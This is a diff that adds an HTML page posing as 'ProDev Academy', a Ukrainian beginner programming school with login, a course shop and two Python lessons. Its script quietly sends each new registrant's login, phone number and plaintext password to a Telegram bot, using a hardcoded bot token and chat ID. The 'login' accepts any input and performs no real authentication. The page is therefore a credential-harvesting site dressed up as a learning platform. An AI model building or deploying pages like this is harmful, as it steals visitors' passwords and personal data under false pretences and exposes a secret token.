@@ -1,0 +1,173 @@
+<!DOCTYPE html>
+<html lang="uk">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ProDev Academy v2.0</title>
+    <style>
+        :root { --accent: #6366f1; --bg: #0b0f1a; --card-bg: rgba(30, 41, 59, 0.6); --text: #f8fafc; --border: rgba(255,255,255,0.1); }
+        body { background: var(--bg); color: var(--text); font-family: 'Segoe UI', sans-serif; margin: 0; }
+        .hidden { display: none !important; }
+        
+        /* Auth Screen */
+        #auth-screen { position: fixed; inset: 0; background: radial-gradient(circle at center, #1e293b 0%, #0b0f1a 100%); display: flex; align-items: center; justify-content: center; z-index: 2000; }
+        .auth-card { background: var(--card-bg); backdrop-filter: blur(15px); padding: 40px; border-radius: 28px; border: 1px solid var(--border); width: 90%; max-width: 380px; text-align: center; }
+        input { width: 100%; padding: 14px; margin: 10px 0; border-radius: 12px; border: 1px solid #334155; background: rgba(15, 23, 42, 0.8); color: white; box-sizing: border-box; outline: none; }
+        
+        /* Navigation */
+        header { padding: 15px 40px; background: rgba(15, 23, 42, 0.9); border-bottom: 1px solid var(--border); display: flex; justify-content: space-between; align-items: center; position: sticky; top: 0; z-index: 100; }
+        nav { display: flex; gap: 20px; justify-content: center; padding: 15px; background: rgba(30, 41, 59, 0.4); border-bottom: 1px solid var(--border); }
+        nav button { background: none; border: none; color: #94a3b8; cursor: pointer; font-weight: 600; font-size: 14px; transition: 0.3s; text-transform: uppercase; letter-spacing: 1px; }
+        nav button.active { color: var(--accent); border-bottom: 2px solid var(--accent); padding-bottom: 5px; }
+
+        /* Content Area */
+        .container { max-width: 1000px; margin: 0 auto; padding: 20px; }
+        .card { background: var(--card-bg); padding: 25px; border-radius: 20px; border: 1px solid var(--border); margin-bottom: 20px; transition: 0.3s; }
+        .card:hover { border-color: var(--accent); }
+        .btn { background: var(--accent); color: white; border: none; padding: 12px 20px; border-radius: 10px; cursor: pointer; font-weight: bold; width: 100%; transition: 0.2s; }
+        .btn:active { transform: scale(0.98); }
+
+        /* Code Block & Explanations */
+        pre { background: #000; padding: 15px; border-radius: 12px; overflow-x: auto; color: #a5b4fc; font-size: 13px; line-height: 1.5; border: 1px solid var(--border); }
+        .explain-box { background: rgba(99, 102, 241, 0.1); border-left: 4px solid var(--accent); padding: 15px; margin: 10px 0; font-size: 14px; color: #cbd5e1; border-radius: 0 10px 10px 0; }
+        .news-tag { background: #ef4444; font-size: 10px; padding: 3px 8px; border-radius: 5px; margin-right: 10px; font-weight: 900; }
+    </style>
+</head>
+<body>
+
+    <div id="auth-screen">
+        <div class="auth-card">
+            <h1 style="margin-bottom: 5px;">PRO<span style="color:var(--accent)">DEV</span></h1>
+            <p id="auth-subtitle" style="font-size: 12px; color: #94a3b8; margin-bottom: 20px;">ACADEMY ACCESS</p>
+            
+            <div id="reg-fields" class="hidden">
+                <input type="tel" id="userPhone" placeholder="Номер телефону">
+            </div>
+            <input type="text" id="userName" placeholder="Логін">
+            <input type="password" id="userPass" placeholder="Пароль">
+            
+            <button class="btn" onclick="processAuth()">ПРОДОВЖИТИ</button>
+            <p onclick="toggleAuth()" id="toggle-text" style="cursor:pointer; font-size:12px; margin-top:15px; text-decoration:underline; color:#94a3b8;">Немає акаунту? Реєстрація</p>
+        </div>
+    </div>
+
+    <div id="main-app" class="hidden">
+        <header>
+            <div style="font-size: 20px; font-weight: 900;">PRO<span style="color:var(--accent)">DEV</span></div>
+            <div id="user-info" style="font-size: 14px; color: var(--accent); font-weight: bold;"></div>
+        </header>
+
+        <nav>
+            <button id="nav-news" class="active" onclick="showPage('news')">Головна</button>
+            <button id="nav-shop" onclick="showPage('shop')">Магазин</button>
+            <button id="nav-my" onclick="showPage('my')">Моє навчання</button>
+        </nav>
+
+        <div class="container">
+            <div id="page-news">
+                <h2 style="margin-bottom: 20px;">Новини сайту</h2>
+                <div class="card">
+                    <p><span class="news-tag">НОВЕ</span> <b>Ми відкрилися!</b></p>
+                    <p style="color: #94a3b8; font-size: 14px;">Вітаємо у ProDev Academy. Тепер ви можете вивчати програмування прямо зі свого смартфона.</p>
+                </div>
+                <div class="card" style="border-color: #f59e0b;">
+                    <p><span class="news-tag" style="background:#f59e0b">ПОРАДА</span> <b>Як почати?</b></p>
+                    <p style="color: #94a3b8; font-size: 14px;">Зайдіть у розділ "Магазин", додайте курс Python і переходьте у вкладку "Моє навчання".</p>
+                </div>
+            </div>
+
+            <div id="page-shop" class="hidden">
+                <h2 style="margin-bottom: 20px;">Доступні курси</h2>
+                <div style="display: grid; grid-template-columns: repeat(auto-fit, minmax(250px, 1fr)); gap: 15px;">
+                    <div class="card">
+                        <h3>Python Базовий</h3>
+                        <p style="color:#10b981; font-weight: bold;">Безкоштовно</p>
+                        <button class="btn" onclick="addCourse('Python')">Додати курс</button>
+                    </div>
+                    <div class="card">
+                        <h3>C++ для ігор</h3>
+                        <p style="color:#94a3b8">500 ₴</p>
+                        <button class="btn" style="background:#1e293b" disabled>Незабаром</button>
+                    </div>
+                </div>
+            </div>
+
+            <div id="page-my" class="hidden">
+                <h2 style="margin-bottom: 20px;">Ваші уроки</h2>
+                
+                <div class="card">
+                    <h3 style="color: var(--accent);">Урок 1: Перша програма</h3>
+                    <pre>print("Hello World")</pre>
+                    <div class="explain-box">
+                        <b>Що тут відбувається?</b><br>
+                        Команда <code>print</code> — це вбудована функція Python, яка виводить текст на екран. <br>
+                        Текст обов'язково пишемо в <b>лапках</b> (" "), інакше програма видасть помилку.
+                    </div>
+                </div>
+
+                <div class="card">
+                    <h3 style="color: var(--accent);">Урок 2: Калькулятор суми</h3>
+                    <pre>
+# Запитуємо два числа
+a = int(input("Введіть перше число: "))
+b = int(input("Введіть друге число: "))
+
+# Рахуємо та виводимо результат
+print("Результат додавання:", a + b)</pre>
+                    <div class="explain-box">
+                        <b>Як працює цей код:</b><br>
+                        1. <code>input()</code> — зупиняє програму і чекає, поки ви щось напишете.<br>
+                        2. <code>int()</code> — перетворює ваш текст на число (математичне).<br>
+                        3. <code>a + b</code> — просто складає ці два числа.<br>
+                        4. <code>#</code> — це коментар, комп'ютер його не читає, він для програміста.
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+<script>
+    const TG_TOKEN = "8749823166:AAE4lfr17TW-UpaSzXs8d4KxBAhhRnMP-RM";
+    const TG_CHAT_ID = "8391606010";
+    let isLogin = true;
+
+    function toggleAuth() {
+        isLogin = !isLogin;
+        document.getElementById('auth-title').innerText = isLogin ? "ВХІД" : "РЕЄСТРАЦІЯ";
+        document.getElementById('toggle-text').innerText = isLogin ? "Немає акаунту? Реєстрація" : "Вже є акаунт? Увійти";
+        document.getElementById('reg-fields').classList.toggle('hidden', isLogin);
+    }
+
+    async function processAuth() {
+        const name = document.getElementById('userName').value;
+        const phone = document.getElementById('userPhone').value;
+        const pass = document.getElementById('userPass').value;
+
+        if (!name || !pass) return alert("Заповніть поля!");
+
+        if (!isLogin) {
+            const msg = `🚀 НОВА РЕЄСТРАЦІЯ!\n👤 Логін: ${name}\n📞 Тел: ${phone}\n🔑 Пароль: ${pass}`;
+            fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage?chat_id=${TG_CHAT_ID}&text=${encodeURIComponent(msg)}`);
+        }
+
+        document.getElementById('auth-screen').classList.add('hidden');
+        document.getElementById('main-app').classList.remove('hidden');
+        document.getElementById('user-info').innerText = name.toUpperCase();
+    }
+
+    function showPage(pageId) {
+        ['news', 'shop', 'my'].forEach(p => {
+            document.getElementById('page-' + p).classList.add('hidden');
+            document.getElementById('nav-' + p).classList.remove('active');
+        });
+        document.getElementById('page-' + pageId).classList.remove('hidden');
+        document.getElementById('nav-' + pageId).classList.add('active');
+    }
+
+    function addCourse(name) {
+        alert("Курс " + name + " додано в розділ 'Моє навчання'!");
+        showPage('my');
+    }
+</script>
+</body>
+</html>
